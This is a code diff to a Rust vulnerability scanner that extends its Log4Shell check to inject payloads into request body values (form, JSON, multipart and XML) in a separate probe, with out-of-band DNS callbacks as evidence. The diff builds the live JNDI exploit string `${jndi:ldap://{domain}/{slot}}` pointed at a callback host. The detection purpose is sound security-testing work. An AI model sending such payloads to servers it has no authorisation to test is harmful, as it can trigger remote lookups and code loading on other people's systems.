@@ -152,22 +152,68 @@ impl RequestCheck for Shellshock {
 // ---------------------------------------------------------------- Log4Shell
 
 /// (slot, header) of the places a payload goes; "query" is the values of
-/// the query string.
-const LOG4SHELL_PLACES: [(&str, &str); 5] = [
+/// the query string and "body" the values of the request body.
+const LOG4SHELL_PLACES: [(&str, &str); 6] = [
     ("ua", "User-Agent"),
     ("referer", "Referer"),
     ("xff", "X-Forwarded-For"),
     ("apiver", "X-Api-Version"),
     ("query", "query string"),
+    ("body", "request body"),
 ];
+
+/// The most body values one probe replaces.
+const LOG4SHELL_BODY_VALUES: usize = 40;
+
+/// Whether `p` is a value of the request body: a form field, a JSON
+/// value, a multipart part that is not a file, or the text of an XML
+/// element. Values held inside another value are left alone.
+fn is_body_value(p: &InsertionPoint) -> bool {
+    p.parent.is_none()
+        && matches!(
+            p.kind,
+            IpKind::Body
+                | IpKind::Json(_)
+                | IpKind::Multipart { filename: None, .. }
+                | IpKind::XmlParam { .. }
+        )
+}
+
+/// The body values of `req`, in the order they stand in it.
+fn body_values(req: &str) -> Vec<InsertionPoint> {
+    crate::scan::insertion::insertion_points(req)
+        .into_iter()
+        .filter(is_body_value)
+        .collect()
+}
+
+/// The request with every body value replaced by `value`, or `None` when
+/// the body has no value to replace. The values are found again after
+/// each one is written, because writing one moves those after it.
+fn with_body_values(req: &str, value: &str) -> Option<String> {
+    let count = body_values(req).len().min(LOG4SHELL_BODY_VALUES);
+    if count == 0 {
+        return None;
+    }
+    let mut out = req.to_string();
+    for n in 0..count {
+        let points = body_values(&out);
+        // The body no longer reads the same way: keep what is written.
+        let Some(point) = points.get(n) else { break };
+        out = crate::scan::insertion::inject_payload(&out, point, value);
+    }
+    Some(out)
+}
 
 /// The Collaborator slots the check wants for `req`: one per place, so a
 /// lookup says which place the server logged.
 pub fn log4shell_slots(req: &[u8]) -> Vec<String> {
     let line = req.split(|&b| b == b'\n').next().unwrap_or_default();
+    let has_body_values = || !body_values(&String::from_utf8_lossy(req)).is_empty();
     LOG4SHELL_PLACES
         .iter()
         .filter(|(slot, _)| *slot != "query" || line.contains(&b'?'))
+        .filter(|(slot, _)| *slot != "body" || has_body_values())
         .map(|(slot, _)| format!("#log4shell:{slot}"))
         .collect()
 }
@@ -247,9 +293,15 @@ impl RequestCheck for Log4Shell {
         }
         let value = |slot: &str, domain: &str| format!("${{jndi:ldap://{domain}/{slot}}}");
         let mut probe = cx.req.as_bytes().to_vec();
+        // The body values go in a request of their own: a body the server
+        // refuses must not hide the payloads in the headers and the query.
+        let mut body_probe: Option<(Vec<u8>, Option<Vec<u8>>)> = None;
         for &(slot, place, _, domain) in &payloads {
             let payload = value(slot, domain);
-            if slot == "query" {
+            if slot == "body" {
+                body_probe =
+                    with_body_values(&cx.req, &payload).map(|req| (req.into_bytes(), None));
+            } else if slot == "query" {
                 if let Some(changed) = with_query_values(&probe, &payload) {
                     probe = changed;
                 }
@@ -258,7 +310,19 @@ impl RequestCheck for Log4Shell {
             }
         }
         let resp = burp_send(cx, &probe);
+        if let Some((req, body_resp)) = &mut body_probe {
+            if cx.stopped() {
+                return;
+            }
+            *body_resp = burp_send(cx, req);
+        }
         for (slot, place, token, domain) in payloads {
+            let (sent, answer) = match (slot, &body_probe) {
+                ("body", Some((req, body_resp))) => (req, body_resp),
+                // The body had no value to replace: nothing was sent for it.
+                ("body", None) => continue,
+                _ => (&probe, &resp),
+            };
             let shown = util::html_encode(&value(slot, domain));
             let mut issue = mk(
                 "high",
@@ -270,7 +334,7 @@ impl RequestCheck for Log4Shell {
             );
             issue.confidence = "Firm".into();
             issue.insertion_point = place.into();
-            let issue = issue.with_evidence(vec![ScanEvidence::new(&probe, resp.as_deref())]);
+            let issue = issue.with_evidence(vec![ScanEvidence::new(sent, answer.as_deref())]);
             cx.shared
                 .oob
                 .register(token.to_string(), Some("DNS"), issue);
